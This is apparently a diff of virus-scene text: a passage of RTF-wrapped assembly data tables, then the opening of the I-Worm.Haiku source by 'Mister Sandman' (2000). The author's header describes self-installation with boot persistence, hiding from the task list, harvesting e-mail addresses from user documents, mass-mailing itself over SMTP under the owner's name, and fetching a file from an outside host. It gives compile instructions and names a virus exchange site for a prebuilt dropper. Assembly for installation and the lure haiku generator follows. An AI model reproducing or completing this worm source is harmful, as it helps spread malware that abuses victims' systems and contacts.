-\par noun_27         db      'orchard',0
-\par noun_28         db      'chestnut',0
-\par noun_29         db      'forest',0
-\par noun_30         db      'leaf',0
-\par noun_31         db      'sun',0
-\par noun_32         db      'winter',0
-\par noun_33         db      'autumn',0
-\par noun_34         db      'summer',0
-\par noun_35         db      'morning',0
-\par noun_36         db      'tree',0
-\par noun_37         db      'branch',0
-\par noun_38         db      'smoke',0
-\par noun_39         db      'grape',0
-\par noun_40         db      'rainbow',0
-\par noun_41         db      'blackness',0
-\par noun_42         db      'shade',0
-\par noun_43         db      'edge',0
-\par noun_44         db      'snowflake',0
-\par noun_45         db      'raindrop',0
-\par noun_46         db      'starling',0
-\par noun_47         db      'stem',0
-\par noun_48         db      'charcoal',0
-\par noun_49         db      'silence',0
-\par noun_50         db      'flurry',0
-\par noun_51         db      'trunk',0
-\par noun_52         db      'gnat',0
-\par noun_53         db      'pear',0
-\par noun_54         db      'strawberry',0
-\par noun_55         db      'breeze',0
-\par noun_56         db      'grass',0
-\par noun_57         db      'silence',0
-\par noun_58         db      'worm',0
-\par noun_59         db      'solstice',0
-\par noun_60         db      'rain',0
-\par noun_61         db      'cauliflower',0
-\par noun_62         db      'dawn',0
-\par noun_63         db      'fire',0
-\par noun_64         db      'splinter',0
-\par noun_65         db      'cedar',0
-\par noun_66         db      'skyline',0
-\par noun_67         db      'mushroom',0
-\par noun_68         db      'foam',0
-\par noun_69         db      'roar',0
-\par noun_70         db      'child',0
-\par @@nound_end     label   byte
-\par 
-\par @@adjt_start    label   byte
-\par adjt_01         db      'reflected',0
-\par adjt_02         db      'calm',0
-\par adjt_03         db      'distant',0
-\par adjt_04         db      'small',0
-\par adjt_05         db      'shifting',0
-\par adjt_06         db      'long',0
-\par adjt_07         db      'overlooking',0
-\par adjt_08         db      'delicate',0
-\par adjt_09         db      'tiny',0
-\par adjt_10         db      'colorful',0
-\par adjt_11         db      'silent',0
-\par adjt_12         db      'noisy',0
-\par adjt_13         db      'faint',0
-\par adjt_14         db      'bruised',0
-\par adjt_15         db      'plucked',0
-\par adjt_16         db      'ripening',0
-\par adjt_17         db      'swollen',0
-\par adjt_18         db      'dark',0
-\par adjt_19         db      'new',0
-\par adjt_20         db      'old',0
-\par adjt_21         db      'brittle',0
-\par adjt_22         db      'steaming',0
-\par adjt_23         db      'decaying',0
-\par adjt_24         db      'single',0
-\par adjt_25         db      'wet',0
-\par adjt_26         db      'bare',0
-\par adjt_27         db      'bright',0
-\par adjt_28         db      'cold',0
-\par adjt_29         db      'heavy',0
-\par adjt_30         db      'purplish',0
-\par adjt_31         db      'fleeting',0
-\par adjt_32         db      'smooth',0
-\par adjt_33         db      'pale',0
-\par adjt_34         db      'imprisoned',0
-\par adjt_35         db      'lightning',0
-\par adjt_36         db      'frozen',0
-\par adjt_37         db      'cupped',0
-\par adjt_38         db      'dewy',0
-\par adjt_39         db      'shriveled',0
-\par adjt_40         db      'fiery',0
-\par adjt_41         db      'hunkered',0
-\par adjt_42         db      'stirring',0
-\par adjt_43         db      'chattering',0
-\par adjt_44         db      'misshapen',0
-\par adjt_45         db      'taut',0
-\par adjt_46         db      'matted',0
-\par adjt_47         db      'visible',0
-\par adjt_48         db      'wild',0
-\par adjt_49         db      'surprising',0
-\par adjt_50         db      'sudden',0
-\par adjt_51         db      'trembling',0
-\par adjt_52         db      'twisting',0
-\par adjt_53         db      'perfect',0
-\par adjt_54         db      'flashing',0
-\par adjt_55         db      'frosted',0
-\par adjt_56         db      'solemn',0
-\par adjt_57         db      'rising',0
-\par adjt_58         db      'lost',0
-\par adjt_59         db      'loved',0
-\par @@adjt_end      label   byte
-\par 
-\par @@dems_start    label   byte
-\par dems_01         db      'this',0
-\par dems_02         db      'that',0
-\par dems_03         db      'these',0
-\par dems_04         db      'those',0
-\par @@dems_end      label   byte
-\par 
-\par @@prep_start    label   byte
-\par prep_01         db      'of',0
-\par prep_02         db      'to',0
-\par prep_03         db      'with',0
-\par prep_04         db      'from',0
-\par prep_05         db      'in',0
-\par prep_06         db      'on',0
-\par @@prep_end      label   byte
-\par 
-\par @@advb_start    label   byte
-\par advb_01         db      'slowly',0
-\par advb_02         db      'calmly',0
-\par advb_03         db      'soon',0
-\par advb_04         db      'suddenly',0
-\par advb_05         db      'eagerly',0
-\par advb_06         db      'afterward',0
-\par advb_07         db      'slightly',0
-\par advb_08         db      'toward',0
-\par advb_09         db      'now',0
-\par @@advb_end      label   byte
-\par 
-\par @@artc_start    label   byte
-\par artc_01         db      'the',0
-\par artc_02         db      'a',0
-\par @@artc_end      label   byte
-\par 
-\par @@link_start    label   byte
-\par link_01         db      'and',0
-\par link_02         db      'or',0
-\par @@link_end      label   byte
-\par 
-\par @@verb_start    label   byte
-\par verb_01         db      'share',0,'shared',0,'s',0
-\par verb_02         db      'stop',0,'stopped',0,'s',0
-\par verb_03         db      'recall',0,'recalled',0,'s',0
-\par verb_04         db      'drive',0,'drove',0,'s',0
-\par verb_05         db      'chase',0,'chased',0,'s',0
-\par verb_06         db      'contain',0,'contained',0,'s',0
-\par verb_07         db      'return',0,'returned',0,'s',0
-\par verb_08         db      'rise',0,'rose',0,'s',0
-\par verb_09         db      'ripple',0,'rippled',0,'s',0
-\par verb_10         db      'move',0,'moved',0,'s',0
-\par verb_11         db      'fall',0,'fell',0,'s',0
-\par verb_12         db      'hang',0,'hung',0,'s',0
-\par verb_13         db      'miss',0,'missed',0,'es',0
-\par verb_14         db      'catch',0,'caught',0,'es',0
-\par verb_15         db      'start',0,'started',0,'s',0
-\par verb_16         db      'tousle',0,'tousled',0,'s',0
-\par verb_17         db      'pass',0,'passed',0,'es',0
-\par verb_18         db      'pluck',0,'plucked',0,'s',0
-\par verb_19         db      'blind',0,'blinded',0,'s',0
-\par verb_20         db      'crush',0,'crushed',0,'es',0
-\par verb_21         db      'awake',0,'awoke',0,'s',0
-\par verb_22         db      'rattle',0,'rattled',0,'s',0
-\par verb_23         db      'pierce',0,'pierced',0,'s',0
-\par @@verb_end      label   byte
-\par 
-\par pattern_01      dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      offset @verb_start,offset @verb_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @prep_start,offset @prep_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end,0
-\par 
-\par pattern_02      dd      offset @prep_start,offset @prep_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      offset @verb_start,offset @verb_end
-\par                 dd      offset @advb_start,offset @advb_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end,0
-\par 
-\par pattern_03      dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      offset @verb_start,offset @verb_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end,0
-\par 
-\par pattern_04      dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @verb_start,offset @verb_end
-\par                 dd      offset @advb_start,offset @advb_end
-\par                 dd      offset @prep_start,offset @prep_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @dems_start,offset @dems_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      offset @prep_start,offset @prep_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end,0
-\par 
-\par pattern_05      dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @verb_start,offset @verb_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @prep_start,offset @prep_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end,0
-\par 
-\par pattern_06      dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      offset @prep_start,offset @prep_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @advb_start,offset @advb_end
-\par                 dd      offset @verb_start,offset @verb_end,0
-\par 
-\par pattern_07      dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      offset @prep_start,offset @prep_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      offset @prep_start,offset @prep_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end,0
-\par 
-\par pattern_08      dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      offset @advb_start,offset @advb_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @verb_start,offset @verb_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end,0
-\par 
-\par pattern_09      dd      offset @prep_start,offset @prep_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @link_start,offset @link_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end,0
-\par 
-\par pattern_10      dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @verb_start,offset @verb_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      offset @prep_start,offset @prep_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @noun_start,offset @noun_end
-\par                 dd      0d0a0d0ah,0d0a0d0ah
-\par                 dd      offset @link_start,offset @link_end
-\par                 dd      offset @artc_start,offset @artc_end
-\par                 dd      offset @adjt_start,offset @adjt_end
-\par                 dd      offset @noun_start,offset @noun_end,0
-\par 
-\par taboo_list      label   byte
-\par                 dd      ?
-\par                 dd      ?
-\par                 dd      ?
-\par                 dd      ?
-\par                 dd      ?
-\par                 dd      ?
-\par                 dd      ?
-\par                 dd      ?
-\par                 dd      ?
-\par                 dd      ?,0
-\par 
-\par seed            dd      ?
-\par word_type       dd      ?
-\par like_a_virgin   db      0
-\par plus_s          db      0
-\par third_sing      db      0
-\par                 end     haiku_start
-\par 
-\par =-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
-\par }{\f2\fs16\cf16 
-\par }}
+=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+
+comment * =================================================================
+
+                    ßß   ßß  ßßßßß  ßßßßßß ßß   ßß ßß   ßß
+                    ßß   ßß ßß   ßß   ßß   ßß  ßß  ßß   ßß
+                    ßßßßßßß ßßßßßßß   ßß   ßßßßß   ßß   ßß
+                    ßß   ßß ßß   ßß   ßß   ßß  ßß  ßß   ßß
+                    ßß   ßß ßß   ßß ßßßßßß ßß   ßß  ßßßßß
+                                  (c) Mister Sandman, 2000
+
+ --´ Introduction ---------------------------------------------------------
+
+  Ahhh... it feels great to be writing this. For some months i thought that
+  Girigat was going to be my last virus. I don't like complaining about the
+  lack of spare time i've been having since about one year ago... what i do
+  want to say is that it seems like i finally managed to find some time, to
+  spend in one of my favorite hobbies: virus writing.
+
+  Enough for that. I should add that i've been fascinated about i-worms and
+  the way they work ever since Spanska, the father of this kind of viruses,
+  released Happy99. With this situation i bet you won't be surprised to see
+  that my latest creation is just that, an i-worm. And, what is quite a pa-
+  radox, this is not the first one i started to write. I still have a co-op
+  pending with Spanska, which i'm sure i'll manage to finish pretty soon.
+
+  The idea to write this i-worm appeared during one of my long e-mail chats
+  with Vecna. We were discussing possible ways of "social engineering", and
+  i suddenly realised that something in fashion, or, at least, pretty inte-
+  resting for almost everyone such as haikus would be a great idea. Writing
+  a haiku generator was factible, and it meant a big advantage: when a user
+  receives an executable file by e-mail, and this file does not run, things
+  become much more suspicious. Instead, when it deals with something funny,
+  something curious which actually works (same happened with Happy99), the-
+  re is even the possibility of getting people sending this program out, to
+  their best friends, on their own!
+
+  Needless to say, i started to put this in practice as soon as i could. In
+  fact this didn't happen until one or two weeks later, but it was ok, sin-
+  ce i didn't expect anyone having had the same weird idea. The haiku gene-
+  rator and the e-mail address searching routine were the toughest parts to
+  code, even though they never meant a significant annoyance. Spending just
+  a few minutes, maybe two hours maximum, and not coding every day, i think
+  this i-worm took me less than one month, which is not much.
+
+ --´ Behavior -------------------------------------------------------------
+
+  Simple but effective. Zen stuff. The first time the i-worm gets executed,
+  it copies itself as "HaikuG.exe" into the Windows directory and registers
+  this file in order to be run in every boot by means of WIN.INI (Win9x) or
+  the Windows registry (WinNT). After this has been done, it's the time for
+  the haiku generator. As you will see, it chooses randomly one between ten
+  possible haiku patterns, which represent the order of the words according
+  to their grammatical category, and then it will proceed to choose the ne-
+  cessary words in a random way, from its own dictionary. Both this dictio-
+  nary and the forementioned patterns correspond to data extracted from ac-
+  tual haikus which have been submitted to any kind of annual contest. More
+  than often, the results look much more coherent even than real haikus, e-
+  ven though there is always the possibility of getting weird stuff as out-
+  put. Well, suming up, the i-worm displays a message box with the recently
+  generated haiku and then performs an API call to ExitProcess.
+
+  The real fun is kept for the next boot-up, you know. This is when the fi-
+  le we called "HaikuG.exe" is run. It proceeds then to make itself invisi-
+  ble in the task list and to check, every 60 seconds, for RNAAPP.EXE, what
+  means there's an Internet connection (either already established, or abo-
+  ut to be so). If such application is active, the i-worm will wait then 90
+  more seconds, just for the case the user is still trying to connect. Once
+  this period of time has already elapsed, Haiku will proceed to search for
+  valid e-mail addresses in the personal "My Documents" folder. This search
+  routine is compatible with plain and formatted text files, saved e-mails,
+  and HTML web pages, and is able to avoid duplicate records, which are di-
+  rectly stored into previously reserved local memory.
+
+  Once the search is done, the i-worm is ready to open a connection via po-
+  rt 25 with an SMTP server, which will be used to send ONE e-mail only, to
+  all the found addresses specifying them as multiple recipients of the sa-
+  me message. This means that many thousand copies of this i-worm might get
+  sent in less than one minute. In order to "disguise" itself better, Haiku
+  retrieves the name of the owner of the infected computer, and uses it, in
+  order to fill the "From:" field in. The addresses the i-worm has been ac-
+  tually sent to are removed from the e-mail body, so that every person who
+  receives the message thinks he's the only recipient. A dropper file which
+  contains the pure i-worm code appears as an attachment, wearing a chinese
+  letter as an icon, under the name "Haiku.exe".
+
+  If no errors have been reported from the above steps, the worm will proc-
+  eed then to uninstall itself from the system, leaving just the HaikuG.exe
+  file in the Windows directory so as to avoid new copies being automatica-
+  lly reinstalled, in the case the haiku generator is run again.
+
+ --´ Payload --------------------------------------------------------------
+
+  Right after the spreading process is over, there's one possibility out of
+  sixteen to see the payload of this i-worm getting triggered. If so, Haiku
+  will open a new connection via port 80 (HTTP) -with members.xoom.com- and
+  then it will download a file called "Haiku.wav", which will be temporari-
+  ly saved in the root directory of the infected user's hard disk.
+
+  This file contains an oriental-alike sound which will be played by the i-
+  worm, which will then delete it and display a message box in order to ma-
+  ke the user read the credits and a chinese proverb which might fit in the
+  spirit this i-worm has been written with :)
+
+ --´ Extra credits --------------------------------------------------------
+
+  I'd like to thank publically those who, somehow, helped me, while writing
+  this i-worm. Without their support, Haiku would have taken a lot of more,
+  who knows how many, time. And maybe it would not be what it is.
+
+  For this reason i thank Vecna, who has given me a lot of ideas and impor-
+  tant code (such as the base64-encoding algorithm), as well as his support
+  in every time i needed it. Calling him a co-author would be too much, but
+  saying his help was unvaluable is the right measure. Also, special thanks
+  go for Z0MBiE. His recursive directory parsing routine, the kind of stuff
+  a VXer is always lazy to code, was a breath of fresh air :)
+
+ --´ Greetings ------------------------------------------------------------
+
+  Besides Vecna and Z0MBiE, i would like to greet Spanska, Perikles and Vi-
+  rusBuster. They know why, so... there is no need to explain that. Special
+  greetings go as well for my family (wife included), they deserve them!
+
+ --´ Some words from our sponsors -----------------------------------------
+
+  What's a life without a smile in our face? let's try to have some fun, by
+  means of several sarcastic comments to some analyses posted by AVers.
+
+ - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - ->8
+  þ Panda Software speaks:
+
+    "I-Worm.Haiku is a worm which by means of electronic mail, arrives as a
+     program which is able of generating "haikus", or small japanese poems,
+     which deal with the spiritual union between men and nature".
+
+     > Spiritual union between men and nature? <g>
+
+    "When executed, I-Worm.Haiku displays a message box with the text:
+
+     Brittle lost worm
+     hangs suddenly of the silent morning
+     this summer with the star"
+
+     > The i-worm displays every time a new message, not always the same o-
+     > ne... seems like they didn't test it in depth, heheh.
+
+    "When this happens it autosends and removes itself from memory".
+
+     > Not only from memory, but from the system!
+
+  þ Sophos speaks:
+
+    "A new computer virus shows its creative touch - by means of generating
+     random Haiku poetry when it infects computers".
+
+     > Thanks a lot for the compliment.
+
+    "The W32/Haiku virus, written by Sandman of the 29A virus-writing gang,
+     uses a table of [...]".
+
+     > Win32, yes. Virus, no. Sandman, no: Mister Sandman, and... ex-29A.
+
+    "Although Haiku can be considered a genuine art form, viruses cause re-
+     al harm to the data of individuals and corporations".
+
+     > Thanks a lot again. I do believe some computer viruses can be consi-
+     > dered genuine art forms, and even, in the case of my i-worm, there's
+      > a further consideration: it doesn't cause any kind of harm.
+
+  þ Computer Associates International (via Yahoo) speaks:
+
+    "... which has the potential to overload network traffic, impacting the
+     availability of resources. The increase in network traffic may degrade
+     eBusiness performance, making end users unable to connect to email and
+     eCommerce sites".
+
+     > WHAT? the highest amount of bytes Haiku may be able to send is some-
+     > thing below 100k in only one connection, before it proceeds to unin-
+     > stall itself from the system! are we speaking about the same? :)
+
+    "This worm is dangerous for eBusinesses because it disguises itself ve-
+     ry cleverly and obtains email addresses from documents rather than ad-
+     dress books [...]".
+
+     > This feature wasn't just new, but thanks anyway.
+
+  þ Symantec speaks (P‚ter Szr dixit):
+
+    "The worm was created by a "long-retired" and founding member [...]".
+
+     > Erhmm... long-retired?
+
+    "Some of the words may have different endings with "s" and "es" respec-
+     tively. The haiku generator follows a logical word order, and the res-
+     ult will not be as unpredictable as in the case of dada poetry".
+
+     > Thank goodness! if i had wished to code a dada-style poem generator,
+     > be sure things would have been much easier :P
+     >
+     > About the "s" and "es"... well, have a look at the code.
+
+    "... and sends itself with the MIME encoded worm attachment".
+
+     > Base64-encoded with MIME headers, which is not the same.
+- - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - ->8
+
+  Something funny as a last comment: none of the AV companies which decided
+  to analyse Haiku mentioned it removes itself from the computer system, as
+  soon as its work has been done. Doesn't this make you think about...?
+
+--´ Compiling instructions ------------------------------------------------
+
+  If you decide to compile this source code, please bear in mind that it is
+  necessary to encrypt manually some text strings by means of a simple "neg
+  al" instruction. This can be easily performed by means of a good hex edi-
+  tor, such as "Hacker's View", even though you will need to pay attention,
+  and check, with the help of this source code, which strings should be en-
+  crypted, and how long they are.
+
+  Anyway, a wise advice would be to download an already compiled dropper of
+  the i-worm from the Virus Caf‚ (www.virusexchange.org/viruscafe). However
+  i will still include the compiling instructions for those persistent guys
+  who feel like to do everything by themselves ;)
+
+  But pretty please, note THIS I-WORM WILL NOT WORK IF YOU JUST COMPILE THE
+  SOURCE CODE YOU ARE READING, OR EVEN IF YOU MAKE ANY MISTAKE WHILE TRYING
+  TO ENCRYPT THE TEXT STRINGS WHICH REQUIRE THIS OPERATION!
+
+  tasm32 -ml -m5 -q -zn Haiku.asm
+  tlink32 -Tpe -aa -c -x Haiku.obj,Haiku.exe,,Import32.lib,,Haiku.res
+  pewrsec Haiku.exe
+
+==¹ I-Worm.Haiku Ì============================================== comment *
+
+                .586p
+                .model  flat
+
+                extrn   GetModuleFileNameA:NEAR
+                extrn   GetWindowsDirectoryA:NEAR
+                extrn   lstrcpyA:NEAR
+                extrn   CopyFileA:NEAR
+                extrn   WriteProfileStringA:NEAR
+                extrn   GetTickCount:NEAR
+                extrn   GetModuleHandleA:NEAR
+                extrn   GetProcAddress:NEAR
+                extrn   CloseHandle:NEAR
+                extrn   Sleep:NEAR
+                extrn   ExitProcess:NEAR
+                extrn   MessageBoxA:NEAR
+                extrn   LocalAlloc:NEAR
+                extrn   RegOpenKeyExA:NEAR
+                extrn   RegQueryValueExA:NEAR
+                extrn   GetCurrentDirectoryA:NEAR
+                extrn   SetCurrentDirectoryA:NEAR
+                extrn   FindFirstFileA:NEAR
+                extrn   FindNextFileA:NEAR
+                extrn   CreateFileA:NEAR
+                extrn   CreateFileMappingA:NEAR
+                extrn   MapViewOfFile:NEAR
+                extrn   UnmapViewOfFile:NEAR
+                extrn   FindClose:NEAR
+                extrn   WSAStartup:NEAR
+                extrn   socket:NEAR
+                extrn   connect:NEAR
+                extrn   recv:NEAR
+                extrn   WSAGetLastError:NEAR
+                extrn   send:NEAR
+                extrn   GlobalAlloc:NEAR
+                extrn   GlobalFree:NEAR
+                extrn   closesocket:NEAR
+                extrn   WriteFile:NEAR
+                extrn   PlaySoundA:NEAR
+                extrn   DeleteFileA:NEAR
+                extrn   LocalFree:NEAR
+                extrn   WSACleanup:NEAR
+
+; ==¹ Haiku(G).exe start Ì==================================================
+
+                .code
+haiku_start:    mov     ecx,104h
+                sub     esp,ecx
+                mov     esi,esp
+                push    ecx ecx esi 0
+                call    GetModuleFileNameA
+                or      eax,eax
+                jz      check_connect            ; A la desesperada ;)
+
+                add     esi,eax
+                sub     esi,5
+                lodsb
+                pop     ecx
+                add     esp,ecx
+                cmp     al,'G'
+                je      check_connect
+
+; --´ HaikuG.exe installation routine -------------------------------------
+
+                mov     esi,ecx
+                mov     ax,2
+                xchg    ecx,eax
+                mul     cx
+                sub     esp,eax
+                mov     edi,esp
+                mov     eax,esi
+
+                push    eax
+                call    push_my_name
+                db      '\HaikuG.exe',0
+push_my_name:   push    edi eax edi
+                call    GetWindowsDirectoryA
+                or      eax,eax
+                jz      worse_start
+
+                add     dword ptr [esp],eax
+                call    lstrcpyA
+                or      eax,eax
+                jz      bad_start
+
+                pop     ecx
+                mov     eax,esp
+                sub     esp,ecx
+                mov     edi,esp
+                cdq
+                inc     dl
+                push    eax edx eax edi 104h
+                push    dword ptr [esp+4]
+                push    dword ptr [esp+10h]
+                dec     dword ptr [esp]
+                call    GetModuleFileNameA
+                or      eax,eax
+                jz      worst_start
+
+                call    CopyFileA
+                or      eax,eax
+                jz      shitty_start
+
+                call    push_run
+                db      'run',0
+push_run:       call    push_windows
+                db      'windows',0
+push_windows:   call    WriteProfileStringA
+                add     esp,30ch
+                jmp     haiku_time
+
+worst_start:    add     esp,108h
+worse_start:    add     esp,8                    ; Vecna: erhmmm :)
+shitty_start:   add     esp,104h
+bad_start:      add     esp,20ch
+
+; --´ Standalone haiku generator ------------------------------------------
+
+haiku_time:     call    init_random
+                mov     eax,((offset @pattern_end-offset @pattern_start)/4)-1
+                lea     esi,dword ptr [@pattern_start]
+                sub     esp,100h
+                mov     edi,esp
+                call    get_rnd_range
+
+                push    edi
+                mov     ecx,4
+                mul     ecx
+                add     esi,eax
+                mov     esi,dword ptr [esi]
+
+                mov     eax,0d0ah
+                stosw
+
+                call    fill_with_20
+
+use_pattern:    lodsd
+                or      eax,eax
+                jz      pattern_done
+
+                cmp     eax,0d0a0d0ah
+                jne     not_a_cr
+
+                call    fill_with_20
+                lodsd
+                stosw
+                call    fill_with_20
+                jmp     use_pattern
+
+not_a_cr:       xchg    edx,eax
+                lodsd
+                push    esi
+                xchg    esi,edx
+                sub     eax,esi
+                mov     ecx,4
+                cdq
+                div     ecx
+                dec     eax
+
+                call    get_rnd_range
+                call    copy_string
+
+                pop     esi
+                jmp     use_pattern
+
+pattern_done:   mov     al,'.'
+                dec     edi
+                stosb
+
+                mov     eax,0d0a0d0ah
+                stosd
+
+                xor     eax,eax
+                stosb
+
+                pop     edi
+                push    0
+                call    push_title
+                db      'Haiku Generator',0
+push_title:     push    edi 0
+                call    MessageBoxA
+                add     esp,100h
+
+                push    0
+                call    ExitProcess
+
+fill_with_20:   mov     al,20h
+                mov     ecx,0ah
+@@set_spaces:   stosb
+                loop    @@set_spaces
+                ret
+
+copy_string:    mov     dword ptr [word_type],0
+                mov     ecx,4
+                mul     ecx
+                add     esi,eax
+
+not_third_sg:   cmp     esi,offset @dems_03
+                jb      not_plural
+
+                cmp     esi,offset @dems_end
+                jb      set_plus_s
+
+not_plural:     cmp     esi,offset @noun_end-4
+                ja      check_adjt
+
+                cmp     esi,offset @noun_start
+                jb      check_adjt
+
+                mov     dword ptr [word_type],'noun'
+                jmp     look_4_word
+
+check_adjt:     cmp     esi,offset @adjt_end-4
+                ja      check_verb
+
+                cmp     esi,offset @adjt_start
+                jb      check_verb
+
+                mov     dword ptr [word_type],'adjt'
+                jmp     look_4_word
+
+check_verb:     cmp     esi,offset @verb_end-4
+                ja      tabooless
+
+                cmp     esi,offset @verb_start
+                jb      tabooless
+
+choose_tense:   mov     eax,9
+                call    get_rnd_range
+                cmp     eax,7
+                ja      past
+
+                cmp     byte ptr [third_sing],0
+                je      tabooless
+
+                mov     byte ptr [third_sing],0
+                mov     esi,dword ptr [esi]
+set_third:      lodsb
+                or      al,al
+                jz      skip_past
+
+                cmp     byte ptr [like_a_virgin],0
+                jne     copy_verb
+
+                add     al,-20h
+                inc     byte ptr [like_a_virgin] ; Wintermute, Owl... THIS
+copy_verb:      stosb                            ; is what you need!!! :P
+                jmp     set_third
+
+skip_past:      lodsb
+                or      al,al
+                jnz     skip_past
+
+attach_the_s:   lodsb
+                or      al,al
+                jz      jump_back
+
+                stosb
+                jmp     attach_the_s
+jump_back:      jmp     @@stuff_done
+
+past:           mov     byte ptr [third_sing],0
+                mov     esi,dword ptr [esi]
+get_2_past:     lodsb
+                or      al,al
+                jne     get_2_past
+                jmp     @@loop_it
+
+set_plus_s:     inc     byte ptr [plus_s]
+                jmp     tabooless
+
+look_4_word:    push    edi eax
+                mov     edx,esi
+                lea     esi,dword ptr [taboo_list]
+
+check_noun:     lodsd
+                or      eax,eax
+                jz      not_taboo
+
+                cmp     eax,edx
+                jne     check_noun
+
+                pop     eax edi
+                mov     esi,edx
+                sub     esi,eax
+
+                cmp     dword ptr [word_type],'noun'
+                jne     set_adjt
+
+                mov     eax,((offset @noun_end-offset @noun_start)/4)-1
+                jmp     get_another
+
+set_adjt:       mov     eax,((offset @adjt_end-offset @adjt_start)/4)-1
+get_another:    call    get_rnd_range
+                jmp     copy_string
+
+not_taboo:      mov     eax,edx
+                mov     edi,esi
+                sub     edi,4
+                stosd
+
+                mov     byte ptr [third_sing],0
+                cmp     byte ptr [plus_s],0
+                jne     nothing_2_add
+
+                inc     byte ptr [third_sing]
+nothing_2_add:  pop     eax edi
+                mov     esi,edx
+tabooless:      mov     esi,dword ptr [esi]
+
+@@loop_it:      lodsb
+                or      al,al
+                jz      check_plural
+
+                cmp     byte ptr [like_a_virgin],0
+                jne     just_store
+
+                add     al,-20h
+                inc     byte ptr [like_a_virgin]
+just_store:     stosb
+                jmp     @@loop_it
+
+check_plural:   cmp     dword ptr [word_type],'noun'
+                jne     @@stuff_done
+
